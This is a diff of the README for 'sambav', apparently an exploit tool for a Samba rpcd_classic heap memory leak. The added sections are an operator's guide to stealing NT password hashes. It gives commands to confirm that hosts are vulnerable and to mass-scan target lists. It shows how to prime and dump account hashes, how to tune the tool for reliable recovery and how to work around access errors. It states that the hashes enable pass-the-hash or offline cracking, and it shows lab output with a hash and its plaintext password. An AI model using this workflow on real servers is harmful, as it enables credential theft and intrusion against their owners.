@@ -50,10 +50,10 @@ sha256sum -c checksums.txt
 ./sambav-linux-amd64 leak 10.0.0.10
 
 # 2. Steal one account's NT hash without knowing it in advance
-./sambav-linux-amd64 steal 10.0.0.10 --victim victim
+./sambav-linux-amd64 steal 10.0.0.10 --victim victim -n 40 --conns 5 --stop
 
 # 3. Dump NT hashes from the rpcd_classic heap while priming accounts
-./sambav-linux-amd64 dump 10.0.0.10 --prime user1,user2 -n 50 --conns 3
+./sambav-linux-amd64 dump 10.0.0.10 --prime user1,user2 -n 60 --conns 5
 
 # 4. Mass-scan a list of targets and save vulnerable hosts to output.txt
 ./sambav-linux-amd64 scan targets.txt -c 50 -t 10 -o output.txt
@@ -153,34 +153,35 @@ Remove-Item Env:GOOS,Env:GOARCH,Env:CGO_ENABLED
 
 ```bash
 ./sambav steal 10.0.0.10 --victim victim
-./sambav steal 10.0.0.10 --victim victim --victim-domain CORP --conns 3 --stop
-./sambav steal 10.0.0.10 --victim victim --expect <nt_hash_hex>
+./sambav steal 10.0.0.10 --victim victim --victim-domain CORP --conns 5 --stop
+./sambav steal 10.0.0.10 --victim sambauser --expect a1b047aa52fe132946576edb159347a2 -n 40 --conns 5 --stop
 ```
 
 | Flag | Description |
 |---|---|
 | `--victim NAME` | Account to prime and attribute (required) |
 | `--victim-domain DOMAIN` | Domain for the victim NTLM bind |
-| `-n, --iters N` | Priming rounds (default: `30`) |
-| `--conns N` | Parallel leak connections (default: `3`) |
+| `-n, --iters N` | Priming rounds (default: `30`; use `40`–`80` if no hash appears) |
+| `--conns N` | Parallel leak connections (default: `3`; `5`–`7` is faster for hash recovery) |
 | `--baseline N` | Baseline leak rounds before priming (default: `2`) |
-| `--expect HEX` | Lab self-check: exit 0 only if this hash was stolen |
+| `--expect HEX` | Lab self-check: exit 0 only if this 32-hex NT hash was stolen |
 | `--stop` | Stop after the first new hash appears |
 
 ### `dump`
 
 ```bash
-./sambav dump 10.0.0.10 --prime user1,user2 -n 50 --conns 3
-./sambav dump 10.0.0.10 --prime-file users.txt -n 0
-./sambav dump 10.0.0.10 --prime user1 --offered 4096 -o heap.bin
+./sambav dump 10.0.0.10 --prime user1,user2 -n 60 --conns 5
+./sambav dump 10.0.0.10 --prime-file users.txt -n 0 --conns 5
+./sambav dump 10.0.0.10 --prime user1 -n 60 --conns 5 --offered 8192 -o heap.bin
 ```
 
 | Flag | Description |
 |---|---|
-| `-n, --iters N` | Iterations (default: `50`; `0` runs until Ctrl-C) |
-| `--conns N` | Leak connections (default: `3`) |
+| `-n, --iters N` | Iterations (default: `50`; `0` runs until Ctrl-C; use `60`–`150` for reliable hash recovery) |
+| `--conns N` | Leak connections (default: `3`; `5`–`7` reclaims more heap buffers per round) |
 | `--prime a,b` | Comma-separated account names to force-load |
-| `--prime-file FILE` | Read account names (one per line) to force-load |
+| `--prime-file FILE` | Read account names (one per line, extra columns ignored) to force-load |
+| `-o, --out FILE` | Save every raw leaked buffer for offline inspection |
 
 ### `scan` / `mass`
 
@@ -221,7 +222,7 @@ See [`examples/targets.txt`](examples/targets.txt).
 - `-o output.txt` — one vulnerable target per line (clean, pipeline-friendly)
 - `--details results.tsv` — TSV columns:
   `target`, `status`, `returned`, `needed`, `errcode`, `nonzero`, `hashes`, `duration_ms`, `error`
-- `--hashes-out hashes.tsv` — TSV columns: `hash`, `user`, `target`
+- `--hashes-out hashes.tsv` — TSV columns: `hash`, `user`, `target` (opportunistic; may be empty because scan does not prime accounts — use `steal`/`dump` for reliable hash extraction)
 
 #### Exit codes
 
@@ -233,6 +234,174 @@ See [`examples/targets.txt`](examples/targets.txt).
 | `scan` | At least one vulnerable target | No vulnerable targets / probe errors only |
 
 Usage errors exit with code `2`.
+
+#### Reading scan outputs
+
+Sample console output:
+
+```text
+[*] scanning 4 target(s): concurrency=4 timeout=5s service=Spooler offered=8192
+[*] vulnerable targets -> output.txt
+[1/4] [!] ERROR 127.0.0.1:1  dial tcp 127.0.0.1:1: connect: connection refused
+[2/4] [+] VULN  samba-vuln  nz=1794 returned=8192
+[3/4] [+] VULN  samba-debug  nz=1795 returned=8192
+[4/4] [!] ERROR nonexistent.invalid  dial tcp: lookup nonexistent.invalid: no such host
+
+=== scan summary ===
+  targets=4 scanned=4 vulnerable=2 safe=0 errors=2 unique_hashes=0 elapsed=685ms
+  vulnerable list: output.txt
+```
+
+- `status` in `--details`: `VULN` (leaked non-zero heap bytes), `SAFE` (SMB/RPC worked but tail was zeroed / patched), or `ERROR` (connection/auth/timeout failure).
+- `output.txt` (vulnerable targets only, one per line):
+
+```text
+samba-debug
+samba-vuln
+```
+
+- `details.tsv`:
+
+```text
+target	status	returned	needed	errcode	nonzero	hashes	duration_ms	error
+samba-debug	VULN	8192	8192	0x00000000	1794		578	
+samba-vuln	VULN	8192	8192	0x00000000	1795		679	
+```
+
+- `hashes.tsv` (`--hashes-out`, one line per unique hash; may be empty on a quiet host because scan is unprimed):
+
+```text
+a1b047aa52fe132946576edb159347a2	sambauser	samba-debug
+```
+
+Use `-q` to hide `safe`/`ERROR` lines (startup headers and the summary are still printed); use `--resume` to skip targets already present in `output.txt`/`details.tsv` and continue a large scan.
+
+---
+
+## How to get the correct hash (step-by-step)
+
+Sambav recovers NT hashes (NTOWF) from the `rpcd_classic` heap. Heap reuse is not fully deterministic, so follow this workflow for reliable results.
+
+### 1. Confirm the target is vulnerable
+
+```bash
+./sambav leak 10.0.0.10
+```
+
+Expected on a vulnerable host (real lab output):
+
+```text
+[0] service=Spooler returned=8192 needed=8192 err=0x00000000 nonzero_after_struct=1794
+    SERVICE_STATUS_PROCESS : 100100000100000001000000000000000000000000000000000000001d02000000000000
+    heap tail (first 96B)  : 0000000502000000010200000000001601000000feff0000010200000000001602000000feff0000...
+
+VULNERABLE - 1794 non-zero bytes leaked past the 36-byte structure
+```
+
+and exit code `0`. `nonzero_after_struct` must be greater than `0`; the exact count varies per host and run.
+
+If you get `SMB status 0xc0000022` (access denied), pass valid SMB credentials for opening `\svcctl`:
+
+```bash
+./sambav leak 10.0.0.10 -u user -p 'password' -d DOMAIN
+```
+
+The SMB session only needs to open the pipe; leaked hashes come from the heap of the Samba RPC worker serving that connection.
+
+### 2. Dump hashes for known account names (recommended)
+
+Prime the accounts you want Samba to load into the worker heap:
+
+```bash
+# One or more accounts (recommended starting point)
+./sambav dump 10.0.0.10 --prime user1,user2 -n 60 --conns 5
+
+# Or read names from a file (one account per line, extra columns ignored)
+./sambav dump 10.0.0.10 --prime-file users.txt -n 60 --conns 5
+```
+
+What the flags mean in practice:
+
+- `--prime user1,user2`: performs a failing NTLM bind as each named account. Samba still looks up the account in `passdb.tdb`, copying its record — including the 16-byte NT hash — into the `rpcd_classic` heap.
+- `--conns 5` instead of the default `3`: more leak connections reclaim more heap buffers per round, so hashes usually appear much faster. Try `--conns 7` if needed.
+- `-n 60` or higher: each round also opens a fresh churn connection and primes on its association group, so recently freed chunks containing account records are reused. If nothing appears, raise `-n` (e.g. `-n 120`) or run `-n 0` and stop with Ctrl-C.
+- Keep `--offered 8192` (default); smaller values leak fewer bytes.
+
+Real output from the lab:
+
+```text
+dumping heap of rpcd_classic via svcctl (5 conns, assoc groups ['0xe57e', '0x112d5', '0x2d6be', '0x32a47', '0x4bd9a']); priming sambauser
+[iter 2 conn 0] NT hash: a1b047aa52fe132946576edb159347a2  user=sambauser
+
+=== 1 unique NT hash(es) seen in the heap ===
+  sambauser        a1b047aa52fe132946576edb159347a2
+```
+
+Lines labelled `[iter N conn C]` come from the persistent leak connections; `[iter N churn]` comes from the fresh connection opened each round. Both are normal.
+
+If a hash is reported as `user=?`, the NT hash is still valid — only the nearby-username heuristic could not identify the name. Include that account in `--prime`/`--prime-file`, or confirm it with `steal --victim <name> --expect <hash>`.
+
+Save raw leaked buffers for offline inspection with `-o`:
+
+```bash
+./sambav dump 10.0.0.10 --prime-file users.txt -n 60 --conns 5 -o heap.bin
+```
+
+### 3. Steal and verify a single account
+
+```bash
+./sambav steal 10.0.0.10 --victim sambauser -n 40 --conns 5 --stop
+```
+
+To verify a known hash (for example from a lab password or `pdbedit -L -w`), add `--expect`:
+
+```bash
+./sambav steal 10.0.0.10 --victim sambauser \
+  --expect a1b047aa52fe132946576edb159347a2 \
+  -n 40 --conns 5 --stop
+```
+
+Expected success output:
+
+```text
+[iter 24 conn 0] NEW NT hash (attributed to sambauser): a1b047aa52fe132946576edb159347a2
+
+stolen NT hash(es) for sambauser: a1b047aa52fe132946576edb159347a2
+lab self-check: expected a1b047aa52fe132946576edb159347a2 -> MATCH
+```
+
+`steal` records a baseline first, primes only the victim, and reports hashes that were not in the baseline. If it reports `no new NT hash appeared`:
+
+- Increase `-n` and `--conns` (e.g. `-n 80 --conns 5` or `-n 150 --conns 7`).
+- Try again after a short pause. If the worker heap already contains a hash from an earlier session, it may be captured in the baseline and not reported as "new"; `dump --prime <victim>` will still display it with username attribution.
+- If the account's password was recently changed (e.g. lab `smbpasswd`), make sure Samba is using the updated `passdb` record before expecting the new hash. Some test containers reset their passdb on restart, so reapply `smbpasswd` after starting the container.
+
+### 4. Confirm the hash is correct
+
+- An NT hash is **16 bytes = 32 hex characters**, no `0x`, no spaces. Example: `a1b047aa52fe132946576edb159347a2` = `MD4(UTF-16LE("ishan123"))`.
+- The extractor finds records containing marker `01 02 00 00 00 00 00 00 10 00 00 00` followed by those 16 bytes, and skips all-zero hashes.
+- Use `steal --victim <name> --expect <32-hex>` for an automated check: exit code `0` plus `lab self-check ... -> MATCH` confirms the hash was leaked.
+- For lab verification on a Samba host, compare with the NT hash column from:
+
+```bash
+pdbedit -L -w
+# e.g. sambauser:1000:...:A1B047AA52FE132946576EDB159347A2:[UX...]
+```
+
+- The leaked value is the NT hash/NTOWF, not the plaintext password. It can be used for pass-the-hash where accepted or for offline cracking.
+
+### 5. Quick troubleshooting
+
+| Symptom | Fix |
+|---|---|
+| `0xc0000022` / access denied | Supply valid SMB creds with `-u`, `-p`, `-d` |
+| `NOT LEAKING` / all-zero tail | Target is patched or different service; try `-s NETLOGON` / `RemoteRegistry` / `WINS` |
+| `0 unique NT hash(es)` in `dump` | Add `--prime` / `--prime-file`; raise `--conns` to 5–7 and `-n` to 60–150 |
+| `no new NT hash` in `steal` | Raise `-n` / `--conns`; hash may already be in baseline — use `dump --prime` |
+| Hash shown with `user=?` | Attribution heuristic missed the name; use `steal --victim NAME --expect HASH` or prime that account |
+| Old hash still leaks after changing a password | The worker heap may still hold a stale passdb copy; restart Samba/`rpcd_classic` (or retry) and confirm the current hash with `pdbedit -L -w` |
+| `scan --hashes-out` is empty | Normal on a quiet host — `scan` is unprimed; use `steal`/`dump` for hash extraction |
+| Target unreachable from Windows | Publish Docker SMB port (`-p 127.0.0.1:1445:445`) and scan `127.0.0.1:1445` |
 
 ---
 
@@ -260,6 +429,7 @@ The client requests `InfoLevel = SERVICE_STATUS_PROCESS` with an attacker-chosen
 4. A leaked heap copy contains the account record with marker:
    `01 02 00 00 00 00 00 00 10 00 00 00` followed by the 16-byte NT hash.
 5. `steal` attributes hashes that appear after priming and were not in the baseline. `dump` cycles through account names and reports unique hashes with a username heuristic based on nearby heap strings.
+6. Both `steal` and `dump` also open a fresh leak connection each round (logs show `churn`), prime on that new association group, and leak again. A fixed connection tends to reuse its existing 8 KB talloc buffer; the fresh connection reclaims recently freed heap chunks that contain the just-loaded account record, which is why extra rounds and `--conns 5`+ make hash recovery reliable.
 
 ### Scanning
 
